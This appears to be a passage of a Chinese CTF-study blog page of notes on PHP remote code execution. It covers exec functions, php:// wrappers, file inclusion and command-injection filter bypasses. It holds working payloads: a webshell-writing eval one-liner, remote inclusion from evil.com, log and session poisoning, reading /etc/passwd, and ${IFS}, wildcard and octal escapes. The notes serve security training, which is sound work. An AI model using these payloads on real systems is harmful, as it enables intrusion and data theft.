@@ -1,0 +1,4798 @@
+
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="utf-8" />
+    <title>RCE 命令 / 代码执行 | lgb的小站</title>
+    <meta name="author" content="lgb" />
+    <meta name="description" content="当我猜到谜底，才发现 一切都已过去，岁月已换了谜底 ——席慕容《谜题》" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+<link rel="stylesheet" href="/css/boards.css" />
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>LGB的小站</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+        <a href="/links">
+            <i class="fa-solid fa-link fa-fw"></i>
+            <span>&ensp;Links</span>
+        </a>
+        
+        <a href="/game">
+            <i class="fa-solid fa-gamepad fa-fw"></i>
+            <span>&ensp;Game</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;LGB的小站</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+                <a href="/links">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-link fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Links</div>
+                    </div>
+                </a>
+                
+                <a href="/game">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-gamepad fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Game</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+<div class="article">
+<div class="board-detail" v-pre>
+    <div class="board-crumb"><a href="/">Home</a> &nbsp;/&nbsp; <a href="/notes/">板块</a> &nbsp;/&nbsp; <span>RCE 命令 / 代码执行</span></div>
+    <h1 class="board-h1">RCE 命令 / 代码执行</h1>
+    <div class="board-meta">Remote Code Execution &nbsp;·&nbsp; 4 篇资料 &nbsp;·&nbsp; 8 个主题</div>
+    <p class="board-intro">从 PHP 基础语法到 RCE-labs 28 关全解：代码执行、命令注入、黑名单与长度限制绕过、无字母数字 RCE 一次收齐。</p>
+    <div class="board-topics">
+        <span class="board-chip">代码执行 vs 命令执行</span>
+        <span class="board-chip">PHP 代码执行函数</span>
+        <span class="board-chip">Shell 运算符</span>
+        <span class="board-chip">黑名单 / 通配符 / 空格过滤</span>
+        <span class="board-chip">无字母数字 RCE</span>
+        <span class="board-chip">长度限制 RCE</span>
+        <span class="board-chip">无参 RCE</span>
+        <span class="board-chip">Level 27 Smarty SSTI</span>
+    </div>
+    <div class="board-toc"><h3>本板块目录</h3><ul>
+        <li><a href="#src-0">RCE 命令执行与绕过速查</a> <span class="board-count">命令执行函数、php:// 包装器、过滤空格/关键字/分隔符</span></li>
+        <li><a href="#src-1">RCE-labs 靶场 28 关详细 Writeup</a> <span class="board-count">Level 0 ~ Level 27 源码 + 解题 + 详解</span></li>
+        <li><a href="#src-2">PHP 基础语法笔记</a> <span class="board-count">变量、数组、超全局变量、函数与类型比较</span></li>
+        <li><a href="#src-3">Cookie RCE 题解</a> <span class="board-count">题目描述、解题过程与 Flag</span></li>
+    </ul></div>
+    <div class="board-sources">
+        <section id="src-0">
+            <h2 class="board-src-title">RCE 命令执行与绕过速查</h2>
+            <p class="board-src-note">命令执行函数、php:// 包装器、过滤空格/关键字/分隔符</p>
+            <div class="content md-body">
+<h1>RCE</h1>
+<p>RCE（Remote Code Execution，远程代码执行）漏洞是指攻击者通过漏洞，能够在目标系统上<strong>==远程执行任意代码==</strong>的安全漏洞。这种漏洞通常允许攻击者在受害主机上执行恶意命令，可能导致系统被完全控制，甚至可能被用来<strong>执行系统级操作</strong>，如删除文件、窃取敏感数据、安装恶意软件等。</p>
+<p>关于rce的php函数都写在了，php学习里面了。</p>
+<h2>命令执行函数</h2>
+<table>
+<thead>
+<tr>
+<th>函数</th>
+<th>说明</th>
+<th>示例代码</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><a href="https://www.php.net/manual/zh/function.system.php"><code>system()</code></a></td>
+<td><code>system()</code> 函数用于在系统权限允许的情况下执行系统命令（Windows 和 Linux 系统均可执行）。</td>
+<td><code>system('cat /etc/passwd');</code></td>
+</tr>
+<tr>
+<td><a href="https://www.php.net/manual/zh/function.exec.php"><code>exec()</code></a></td>
+<td><code>exec()</code> 函数可以执行系统命令，但不会直接输出结果，而是将结果保存到数组中。</td>
+<td><code>exec('cat /etc/passwd', $result); print_r($result);</code></td>
+</tr>
+<tr>
+<td><a href="https://www.php.net/manual/zh/function.shell-exec.php"><code>shell_exec()</code></a></td>
+<td><code>shell_exec()</code> 函数执行系统命令，但返回一个字符串类型的变量来存储系统命令的执行结果。</td>
+<td><code>echo shell_exec('cat /etc/passwd');</code></td>
+</tr>
+<tr>
+<td><a href="https://www.php.net/manual/zh/function.passthru.php"><code>passthru()</code></a></td>
+<td><code>passthru()</code> 函数执行系统命令并将执行结果输出到页面中，支持二进制数据。</td>
+<td><code>passthru('cat /etc/passwd');</code></td>
+</tr>
+<tr>
+<td><a href="https://www.php.net/manual/zh/function.popen.php"><code>popen()</code></a></td>
+<td><code>popen()</code> 函数执行系统命令，但返回一个资源类型的变量，需要配合 <code>fread()</code> 函数读取结果。</td>
+<td><code>$result = popen('cat /etc/passwd', 'r'); echo fread($result, 100);</code></td>
+</tr>
+<tr>
+<td><a href="https://www.php.net/manual/zh/language.operators.execution.php">反引号 ``</a></td>
+<td>反引号用于执行系统命令，返回一个字符串类型的变量来存储命令的执行结果。<strong>注意：关闭了 <a href="https://www.php.net/manual/zh/function.shell-exec.php">shell_exec()</a> 时反引号运算符是无效的</strong></td>
+<td><code>echo `cat /etc/passwd`</code></td>
+</tr>
+</tbody>
+</table>
+<p>源代码</p>
+<pre><code class="language-php">$code = $function . &quot;(&quot; . $content . &quot;);&quot;;
+eval($code);
+</code></pre>
+<h3>popen()</h3>
+<pre><code class="language-php">popen(string $command, string $mode): resource|false
+</code></pre>
+<ul>
+<li><strong><code>$command</code></strong>：要执行的命令字符串（例如 <code>"ls -l"</code>）。</li>
+<li><strong><code>$mode</code></strong>：管道模式，只能是 <code>'r'</code>（读取）或 <code>'w'</code>（写入）。</li>
+</ul>
+<p>绕过payload</p>
+<pre><code class="language-php">content='cat /flag','r');$handle=popen('cat /flag','r');echo fread($handle,100);//
+</code></pre>
+<h3>fread</h3>
+<p>是 PHP 中用于<strong>从已打开的文件指针中读取指定长度字节</strong>的函数。</p>
+<pre><code class="language-php">fread(resource $handle, int $length): string|false
+</code></pre>
+<pre><code class="language-php">$result = popen('cat /etc/passwd', 'r'); 
+echo fread($result, 100);
+</code></pre>
+<h2>PHP流包装器</h2>
+<p><strong>流包装器</strong>是 PHP 中提供的一种统一接口，允许开发者使用相同的函数（如 <code>fopen()</code>、<code>file_get_contents()</code>、<code>include</code> 等）来访问不同类型的资源，而不仅仅是本地文件系统。</p>
+<h2>eval()执行</h2>
+<pre><code class="language-php">&lt;?php
+if (isset($_REQUEST['cmd'])) {
+    eval($_REQUEST[&quot;cmd&quot;]);
+} else {
+    highlight_file(__FILE__);
+}
+?&gt;
+</code></pre>
+<p>对于这种题，直接传<code>cmd =system('ls ');</code> 就可以找到flag</p>
+<p>或者上传一个webshell</p>
+<pre><code class="language-url">http://&lt;目标网址&gt;/?cmd=fputs(fopen('muma.php','w'),'&lt;?php @eval($_POST[a]);?&gt;');
+</code></pre>
+<p>然后蚁剑连接即可</p>
+<p>其中传<code>a=phpinfo();</code>  可以查看当前php环境的<strong>配置信息</strong>。</p>
+<h2>花括号（大括号）</h2>
+<p>在 PHP 的<strong>双引号字符串</strong>（或 heredoc 语法）中，<code>{$bytes}</code> 这种写法叫做<strong>复杂（花括号）语法</strong>，用于明确表示<strong>变量名或表达式的边界</strong>。</p>
+<p>花括号内可以是任意 <strong>==PHP 表达式==</strong></p>
+<h2>文件包含</h2>
+<h3>include()</h3>
+<p>include() 括号里面的东西必须是<strong>字符串</strong>，后面跟<strong>文件路径字符串</strong>。</p>
+<p>实际上 include 不是函数，而是<strong>==语言构造器==</strong>，后面可以不加括号。（类似于 echo）</p>
+<p>包含的内容中，<strong>==PHP 代码==</strong>会直接执行，<strong>==纯文本==</strong>会直接显示出来。</p>
+<p><code>include($_GET["file"]);</code> 期望的参数是<strong>==文件路径==</strong>（或流标识符），而不是 PHP 代码本身。</p>
+<p>文件包含发生在应用程序动态引入外部文件时，<strong>未能对用户输入的文件名进行充分的==安全检查和过滤==</strong>。攻击者可以利用它读取敏感文件（如配置文件、源代码）或在服务器上执行任意代码。</p>
+<p>当开发者为了代码复用（如引入页头、页尾、配置文件），而将<strong>==用户可控的变量==</strong>（如 <code>$_GET['file']</code>）直接拼接到这些函数中时，就会产生文件包含安全风险。</p>
+<p>根据包含的文件类型分为<strong>两类</strong>：</p>
+<p><img alt="image-20260508190439301" src="RCE/../Web安全/image-20260508190439301.png" /></p>
+<p>如果 <code>allow_url_include=On</code>，则可以包含远程 URL 执行任意代码：</p>
+<pre><code class="language-php">include ('http://evil.com/shell.txt');   //必须带单引号
+</code></pre>
+<blockquote>
+<p>远程文件包含可用链接(<?php @eval($_POST['a']); ?>)：
+https://raw.githubusercontent.com/ProbiusOfficial/PHPinclude-labs/main/RFI
+https://gitee.com/Probius/PHPinclude-labs/raw/main/RFI</p>
+</blockquote>
+<p>在 PHP 中，以下函数是导致文件包含的常见根源：</p>
+<ul>
+<li><code>include()</code></li>
+<li><code>require()</code></li>
+<li><code>include_once()</code></li>
+<li><code>require_once()</code></li>
+</ul>
+<p>区别：</p>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">函数</th>
+<th style="text-align: left;">失败时</th>
+<th style="text-align: left;">可重复包含</th>
+<th style="text-align: left;">典型使用场景</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>include</code></td>
+<td style="text-align: left;">警告，继续</td>
+<td style="text-align: left;">是</td>
+<td style="text-align: left;">模板、非关键组件</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>require</code></td>
+<td style="text-align: left;">致命错误，终止</td>
+<td style="text-align: left;">是</td>
+<td style="text-align: left;">核心配置、必要函数库</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>include_once</code></td>
+<td style="text-align: left;">警告，继续</td>
+<td style="text-align: left;">否</td>
+<td style="text-align: left;">函数库（防重复定义）</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>require_once</code></td>
+<td style="text-align: left;">致命错误，终止</td>
+<td style="text-align: left;">否</td>
+<td style="text-align: left;">类定义、关键依赖</td>
+</tr>
+</tbody>
+</table>
+<p>使用方法都是类似的。</p>
+<h2>php://input伪协议</h2>
+<p><strong><code>php://input</code></strong> 是 PHP 提供的一个只读（read-only）数据流包装器（stream wrapper）。它的核心功能是<strong>允许你读取原始的 HTTP ==请求体（Request Body）数据==</strong>。</p>
+<p>数据源：它读取的是 “RAW POST DATA”，即最原始的、<strong>未经任何解析</strong>的 HTTP 请求体。</p>
+<p>这与 <strong>$POST 超全局数组</strong>完全不同。$POST 仅能解析 <code>application/x-www-form-urlencoded</code>或 <code>multipart/form-data</code>类型的请求，并将其转换为<strong>==关联数组==</strong>。</p>
+<pre><code class="language-php">&lt;?php
+if (isset($_GET['file'])) {
+    if ( substr($_GET[&quot;file&quot;], 0, 6) === &quot;php://&quot; ) {
+        include($_GET[&quot;file&quot;]);
+    } else {
+        echo &quot;Hacker!!!&quot;;
+    }
+} else {
+    highlight_file(__FILE__);
+}
+?&gt;
+&lt;hr&gt;
+i don't have shell, how to get flag? &lt;br&gt;
+&lt;a href=&quot;phpinfo.php&quot;&gt;phpinfo&lt;/a&gt;
+</code></pre>
+<p>这种可以构造url</p>
+<pre><code>http://challenge-3c30355f64bb72d6.sandbox.ctfhub.com:10800/?file=php://input
+</code></pre>
+<p>然后传递post参数传递<code>&lt;?php system("ls")?&gt;</code>  就可以进行RCE</p>
+<h2>php://filter</h2>
+<p><code>php://filter</code>是 PHP 提供的一种<strong>元包装器</strong>（meta-wrapper），它的核心功能<strong>不是读写数据</strong>，而是在数据流被<code>打开、读取或写入</code>时，像一个过滤器一样对流中的数据进行<strong>==处理或转换==</strong>。你可以把它想象成一个数据加工管道。原始数据从一端进入，经过一个或多个“过滤器”的处理，最终转换后的数据从另一端输出。</p>
+<p>基本语法</p>
+<pre><code class="language-php">php://filter/read=&lt;过滤器链&gt;/resource=&lt;目标文件&gt;
+</code></pre>
+<ul>
+<li><code>read=</code>：指定应用于读取操作的过滤器链（可以省略 <code>read=</code>，直接写过滤器）。</li>
+<li><code>&lt;过滤器链&gt;</code>：一个或多个过滤器名称，用竖线 <code>|</code> 连接，数据会依次经过这些过滤器处理。</li>
+<li><code>/resource=</code>：指定要读取的目标资源（如服务器上的一个文件）。</li>
+</ul>
+<p>只能读取<strong>==本地的文件==</strong></p>
+<p>常用的转换器类型：</p>
+<p><strong>转换类</strong>：
+<code>convert.base64-encode</code>：将文件内容 Base64 编码
+<code>convert.base64-decode</code>：Base64 解码（需配合编码使用）</p>
+<p><code>convert.iconv.UTF-8.UTF-16</code>：UTF-8 转 UTF-16
+<code>convert.iconv.UTF-8.GBK</code>：UTF-8 转 GBK（中文编码）</p>
+<p><code>convert.iconv.UTF-8.UTF-16LE</code>：UTF-8 转 UTF-16LE
+<code>convert.iconv.UTF-8.UTF-16BE</code>：UTF-8 转 UTF-16BE</p>
+<p><strong>字符串处理类</strong>：
+<code>string.toupper</code>：转为大写
+<code>string.rot13</code>：ROT13 加密
+<strong>压缩类</strong>：
+<code>zlib.deflate</code>：压缩数据
+<code>zlib.inflate</code>：解压数据</p>
+<pre><code class="language-php">&lt;?php
+error_reporting(E_ALL);
+if (isset($_GET['file'])) {
+    if ( substr($_GET[&quot;file&quot;], 0, 6) === &quot;php://&quot; ) {
+        include($_GET[&quot;file&quot;]);
+    } else {
+        echo &quot;Hacker!!!&quot;;
+    }
+} else {
+    highlight_file(__FILE__);
+}
+?&gt;
+&lt;hr&gt;
+i don't have shell, how to get flag? &lt;br&gt;
+flag in &lt;code&gt;/flag&lt;/code&gt;
+i don't have shell, how to get flag?
+flag in /flag
+</code></pre>
+<p>这个可以构造url</p>
+<pre><code>http://challenge-3339ae4b80a8fe4c.sandbox.ctfhub.com:10800/?file=php://filter/resource=/flag
+</code></pre>
+<p>来查看flag</p>
+<h3>绕过 filter 关键字限制</h3>
+<p>当 <code>preg_match('/base|rot/i', $file)</code> 过滤了 base64 和 rot13 关键字时，可以使用 <code>convert.iconv.*</code> 系列 filter 绕过，因为 iconv 不包含被过滤的关键字：</p>
+<pre><code>php://filter/convert.iconv.UTF-8.UTF-7/resource=flag.php     # UTF-7编码
+php://filter/convert.iconv.UTF-8.UTF-16LE/resource=flag.php   # UTF-16LE编码
+php://filter/convert.iconv.UTF-8.UCS-2LE/resource=flag.php    # UCS-2LE编码
+php://filter/convert.quoted-printable-encode/resource=flag.php # QP编码
+php://filter/zlib.deflate/resource=flag.php                   # zlib压缩
+php://filter/string.toupper/resource=flag.php                 # 大写转换
+</code></pre>
+<h3>日志包含 getshell</h3>
+<p>当存在文件包含漏洞但无法直接执行代码时，可以通过包含服务器日志文件来 getshell：</p>
+<ol>
+<li>发送请求，在 User-Agent 中插入一句话木马：<code>&lt;?php @eval($_POST[a]);?&gt;</code></li>
+<li>该请求会被记录到 nginx/apache 的 access.log 中</li>
+<li>通过文件包含漏洞包含日志文件（如 <code>/var/log/nginx/access.log</code>）</li>
+<li>日志中的 PHP 代码被执行，成功 getshell</li>
+</ol>
+<p>常见日志路径：
+- Nginx: <code>/var/log/nginx/access.log</code>、<code>/var/log/nginx/error.log</code>
+- Apache: <code>/var/log/apache2/access.log</code>、<code>/var/log/httpd/access_log</code>
+- SSH: <code>/var/log/auth.log</code></p>
+<h3>Session 文件包含</h3>
+<p>如果存在文件包含且可以控制 session 中的内容（如用户名），可以：
+1. 注册用户名为 <code>&lt;?php @eval($_POST[a]);?&gt;</code> 
+2. Session 文件会保存该用户名
+3. 包含 session 文件（路径如 <code>/tmp/sess_&lt;PHPSESSID&gt;</code>）即可 getshell</p>
+<h2>路径穿越</h2>
+<pre><code>http://challenge-eb543f10e73658b3.sandbox.ctfhub.com:10800/?file=flag/../../../../etc/passwd
+</code></pre>
+<h2>命令注入</h2>
+<p>命令执行指的是由于应用程序对<strong>==用户输入过滤不严==</strong>，攻击者可以通过提交恶意构造的参数破坏命令语句结构，从而让服务器 执行任意操作系统命令。</p>
+<h3>dd命令</h3>
+<p><strong>dd</strong> 命令用于按块读取和写入数据，是复制文件、备份分区以及制作镜像文件的常用工具。</p>
+<pre><code class="language-shell">dd if=input.txt of=/dev/stdout bs=1M
+</code></pre>
+<p>可以直接将命令输出到终端。</p>
+<h3>命令分隔符</h3>
+<table>
+<thead>
+<tr>
+<th>符号</th>
+<th>含义</th>
+<th>Linux/Unix</th>
+<th>Windows</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>；</td>
+<td>然后（顺序执行两个命令）</td>
+<td>可以使用</td>
+<td>不能使用</td>
+</tr>
+<tr>
+<td>&amp;&amp;</td>
+<td>成功了才</td>
+<td>可以使用</td>
+<td>可以使用</td>
+</tr>
+<tr>
+<td>||</td>
+<td>失败了就</td>
+<td>可以使用</td>
+<td>可以使用</td>
+</tr>
+<tr>
+<td>|</td>
+<td>管道符（前一个命令的标准输出作为后一个命令的标准输入）</td>
+<td>可以使用</td>
+<td>可以使用</td>
+</tr>
+</tbody>
+</table>
+<p><code>&amp;</code>在url中最好写成<code>%26</code>的形式，因为&amp;在url中有<strong>特殊的意义</strong>，url中会用<code>&amp;</code>当做查询字符串的<strong>参数分隔符</strong>。</p>
+<p>写成<code>%26</code>后就可以直接当成<strong>普通的字符串</strong>出入服务器了。</p>
+<h3>绕过命令分隔符</h3>
+<h4>%0a</h4>
+<p>url编码的换行符（\n）   <code>%0a</code>   可以充当空格，也可以充当<strong>命令分隔符</strong>。</p>
+<p><img alt="image-20260510162736279" src="RCE/../Web安全/image-20260510162736279.png" /></p>
+<p>对于这道题可以构造payload：</p>
+<pre><code>127.0.0.1 %0a ls
+</code></pre>
+<h4>?&gt;</h4>
+<p><code>?&gt;</code>是PHP的结束标签，会<strong>自动结束前面的语句</strong>。不需要加分号。在某些拼接场景中可以用于截断后续代码。</p>
+<h3>字符串过滤</h3>
+<p>如果通过字符串过滤不让使用某些命令可采取以下几种方法</p>
+<p>例如<code>cat</code>命令不能用时可以使用<code>tac</code></p>
+<h4>引号绕过</h4>
+<p>在Bash中，引号（单引号<code>'</code>、双引号<code>"</code>、反引号）的主要作用是<strong>分组和解析控制</strong>，而不是成为最终命令的一部分。Shell会在执行命令前先进行<strong>引号去除（Quote Removal）</strong> 处理。</p>
+<p><code>c"at"</code>、<code>c'at'</code>、<code>c""at</code>最终都会变成 <code>cat。</code></p>
+<h4>shell特殊字符</h4>
+<ul>
+<li>
+<p><code>$!</code> 代表上一个后台进程的 PID，如果没有后台任务，它为空，不影响结果。</p>
+</li>
+<li>
+<p><strong><code>$@</code> 是特殊shell参数</strong>：</p>
+</li>
+<li><code>$@</code> 扩展为所有位置参数，但在这种上下文中没有参数时，它扩展为空</li>
+<li><code>ca$@t</code> → <code>ca</code> + <code>（空）</code>+ <code>t</code> = <code>cat</code></li>
+</ul>
+<p>就是执行一个文件时的添加的参数</p>
+<h3>$( ) 命令替换嵌套</h3>
+<p><code>$( )</code> 和反引号功能相同，但 <code>$( )</code> 支持<strong>嵌套</strong>，且可读性更好：</p>
+<pre><code class="language-bash">echo $(cat $(ls))
+echo $(cat /flag)
+</code></pre>
+<p>可以配合 printf 做更多绕过：</p>
+<pre><code class="language-bash">cat $(printf &quot;\x2f&quot;)flag          # cat /flag (十六进制绕过/)
+cat $(printf &quot;\57&quot;)flag            # cat /flag (八进制绕过/)
+$(printf &quot;\143\141\164&quot;) /flag     # cat /flag (八进制绕过cat)
+</code></pre>
+<pre><code class="language-shell">for arg in &quot;$@&quot;; do
+    echo &quot;  [$arg]&quot;
+done
+</code></pre>
+<p>执行</p>
+<pre><code class="language-shell">./test.sh hello &quot;world of shells&quot; foo
+</code></pre>
+<p>输出结果</p>
+<pre><code class="language-shell"> [hello]
+  [world of shells]
+  [foo]
+
+</code></pre>
+<h2>过滤空格</h2>
+<h3>${IFS}</h3>
+<p>是<strong>shell变量</strong></p>
+<p>在Bash中<strong>IFS</strong>默认为<strong>空格</strong>、制表符、换行符</p>
+<p>可以构造payload</p>
+<pre><code>127.0.0.1;cat$IFS/etc/passwd              //限制如果是cat$IFSflag.php   IFS会与.前面结合在一起，会解析错误
+127.0.0.1;cat$IFS$9/etc/passwd
+如果{}被过滤用上面那个
+127.0.0.1;cat{$IFS}/etc/passwd
+</code></pre>
+<h3>输入重定向&lt;</h3>
+<pre><code class="language-shell">cat&lt;flag.txt
+</code></pre>
+<p>和cat flag.txt效果一样</p>
+<h3>Tab键</h3>
+<p><code>%09</code>是URL编码的TAB键，可以充当<strong>==空格==</strong>使用</p>
+<h3>重定向</h3>
+<p>当命令回显被重定向屏蔽时（如 <code>system($cmd."&gt;/dev/null 2&gt;&amp;1");</code>），可以用命令分隔符先结束原命令：</p>
+<pre><code class="language-php">$cmd=cat /flag;   //用命令分隔符分开，先执行cat，后面的 &gt;/dev/null 2&gt;&amp;1 被分离
+</code></pre>
+<h2>过滤目录分隔符</h2>
+<h3>路径转跳法</h3>
+<pre><code>ping 127.0.0.1 &amp; cd flag_is_here &amp; cat flat.txt 
+和ping 127.0.0.1 ; cd flag_is_here ; cat flat.txt 
+</code></pre>
+<p>第一个用&amp;，每个命令会在<strong>==各自的子shell==</strong>中异步执行，所以不能查看<code>flag_is_here/flag.txt</code></p>
+<p>第二种方法是顺序执行，可以<strong>正常查看</strong></p>
+<h3>八进制绕过法，和十六进制绕过法</h3>
+<p><strong>$(printf  "\57")</strong>   </p>
+<p><strong>$(printf  "\x2f")</strong></p>
+<p>用他俩来代替<code>/</code></p>
+<ul>
+<li><strong><code>$( ... )</code></strong> 是 shell中的<strong>命令替换</strong>（command substitution）语法。
+  它会执行括号内的命令，然后将其输出替换到当前位置。</li>
+<li><strong><code>printf</code></strong> 是一个 <strong>shell 内置命令</strong>（bash 等）或外部程序（<code>/usr/bin/printf</code>），用于格式化输出。</li>
+</ul>
+<h2>过滤关键字</h2>
+<p>例如绕过<code>flag</code></p>
+<h3>使用通配符</h3>
+<p><strong>使用通配符</strong>：<code>f*</code> 或 <code>fla?</code></p>
+<ul>
+<li>
+<p>*（星号）：匹配任意长度（包括零）的任何字符。</p>
+</li>
+<li>
+<p>?（问号）：匹配恰好一个任意字符。</p>
+</li>
+</ul>
+<p>示例：假设一个目录下有这些文件：<code>flag.txt, flag.php, logo.png</code>。</p>
+<p>命令 <code>cat f*</code> 会被Shell扩展为 <code>cat flag.txt flag.php</code></p>
+<p>命令 <code>cat fl?g.txt</code> 会被扩展为 <code>cat flag.txt</code></p>
+<h3>使用引号或转义</h3>
+<p><strong>使用引号或转义</strong>：<code>cat fl''ag</code> 或 <code>cat fl\ag</code>，但黑名单过滤的是这些字符本身，即使用引号，字符串<code>fl''ag</code>里依然包含<code>ag</code>，可能会被正则匹配到<code>flag</code>这个词。此方法可能无效。</p>
+<ul>
+<li>
+<p>原理分析：</p>
+</li>
+<li>
+<p>安全过滤层面：检查字符串<code>cat fl\ag.txt</code>。</p>
+</li>
+<li>
+<p>Shell执行层面：如果Payload成功通过了过滤，Shell会解析<code>cat fl\ag.txt</code>。Shell看到反斜杠<code>\</code>，它会将其解释为“<strong>转义下一个字符</strong>”，于是<code>\a</code>就被解释为<strong>==普通的字母a==</strong>。因此，整个参数最终被Shell理解为flag.txt。</p>
+</li>
+<li>
+<p><strong>原理分析</strong>：</p>
+</li>
+<li><strong>安全过滤层面</strong>：检查字符串<code>fl'ag'.txt</code></li>
+<li><strong>Shell执行层面</strong>：如果Payload成功通过了过滤，Shell会解析<code>fl'ag'.txt</code>。Shell会将<code>fl</code>、<code>ag</code>和<code>.txt</code>拼接起来（引号内的内容被直接连接），最终参数就是<code>flag.txt</code>。</li>
+</ul>
+<p>shell中<strong>相邻</strong>（没有空格）的字符串会直接<strong>拼接在一起</strong></p>
+<pre><code class="language-php">echo 12''23
+#输出结果是1223
+</code></pre>
+<h3>通配符路径</h3>
+<p>直接 <code>?a?</code> <code>/??a?</code> 是成功的前提是<strong>环境配置正确</strong>：
+- $PATH 包含 /bin 或 /usr/bin，且 cat 存在于这些目录。
+- Shell 能正确解析命令。</p>
+<pre><code>/???/?a??64 /??a?  # 使用 /bin/base64 /flag
+/bin/?a? /??a?      # 使用 /bin/cat /flag
+/bin/ca* /flag.txt
+</code></pre>
+<h2>注释</h2>
+<p><strong>#</strong></p>
+<ul>
+<li>
+<p><strong>#是shell中的==注释符==</strong></p>
